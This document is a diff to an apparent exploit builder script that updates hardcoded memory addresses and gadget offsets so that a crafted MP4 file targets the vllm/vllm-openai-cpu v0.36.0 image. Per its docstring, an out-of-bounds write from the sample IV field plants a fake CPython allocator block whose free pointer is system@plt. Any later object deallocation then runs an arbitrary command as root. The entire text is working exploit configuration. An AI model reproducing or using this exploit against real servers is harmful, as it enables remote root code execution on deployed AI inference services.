@@ -5,7 +5,7 @@ The 4-sample `senc` stages the two fixed-address landings and plants the fake
 allocator block at A0 = _PyRuntime.mem.ctx; `obj.free` is set to system@plt, so
 any Python object deallocation after the write runs `system(<command>)`.
 
-Defaults target vllm/vllm-openai-cpu:v0.35.0 (CPython 3.14.10, amd64).
+Defaults target vllm/vllm-openai-cpu:v0.36.0 (CPython 3.14.11, amd64).
 
 Usage:
   python3 build.py --cmd 'id>/tmp/pwned_s2' --out drain.mp4
@@ -15,31 +15,31 @@ Options:
   --cmd TEXT     command executed as root on the target (default: id>/tmp/pwned_s2)
   --out PATH     output file (default: drain.mp4)
   --drain N      benign class-64 drain samples (default: 2000)
-  --x1 ADDR      fixed writable .data slot holding W1 (default: 0x13c2980)
-  --w1 ADDR      fixed .bss landing for the first staged write (default: 0x1476ed0)
-  --a0 ADDR      _PyRuntime.mem.ctx (default: 0x1429d48)
+  --x1 ADDR      fixed writable .data slot holding W1 (default: 0xd5d760)
+  --w1 ADDR      fixed .bss landing for the first staged write (default: 0xde95b0)
+  --a0 ADDR      _PyRuntime.mem.ctx (default: 0xd99228)
 
-The defaults are constants of the vllm/vllm-openai-cpu:v0.35.0 amd64 image
-(static, non-PIE CPython 3.14.10); for v0.34.0 (CPython 3.12.16) use
---x1 0x1256ed0 --w1 0x13db1d0 --a0 0x136aff0 with the 3.12 allocator addresses
-from git history, or run offsets.py against the image.
+The defaults are constants of the vllm/vllm-openai-cpu:v0.36.0 amd64 image
+(static, non-PIE CPython 3.14.11); for v0.35.0 (CPython 3.14.10) use
+--x1 0x13c2980 --w1 0x1476ed0 --a0 0x1429d48 with the 3.14.10 allocator
+addresses from git history, or run offsets.py against the image.
 """
 import argparse
 import struct
 
-A0_DEFAULT = 0x1429d48          # _PyRuntime.mem.ctx (CPython 3.14.10 / vLLM 0.35.0)
-X1_DEFAULT = 0x13c2980          # writable .data slot whose qword is W1 (rl_readline_name)
-W1_DEFAULT = 0x1476ed0          # .bss landing (qword 0) ("empty")
+A0_DEFAULT = 0xd99228           # _PyRuntime.mem.ctx (CPython 3.14.11 / vLLM 0.36.0)
+X1_DEFAULT = 0xd5d760           # writable .data slot whose qword is W1 (_PyExc_NameError)
+W1_DEFAULT = 0xde95b0           # .bss landing (qword 0) (NameError_methods)
 CMD_OFF = 0x50                  # command offset inside the fake block
 IVLEN = 255                     # per_sample_iv_size = OOB write length
 DRAIN_IV = 16
 
 # fixed image constants used by the fake allocator block
-MEM_MALLOC = 0x18039c0
-MEM_CALLOC = 0x18475c4
-MEM_REALLOC = 0x182b580
-MEM_FREE = 0x1803756
-SYSTEM_PLT = 0x133f580
+MEM_MALLOC = 0x1201ec0
+MEM_CALLOC = 0x125db00
+MEM_REALLOC = 0x122a200
+MEM_FREE = 0x1201bc0
+SYSTEM_PLT = 0xcd6b80
 
 
 def box(t, p=b''):
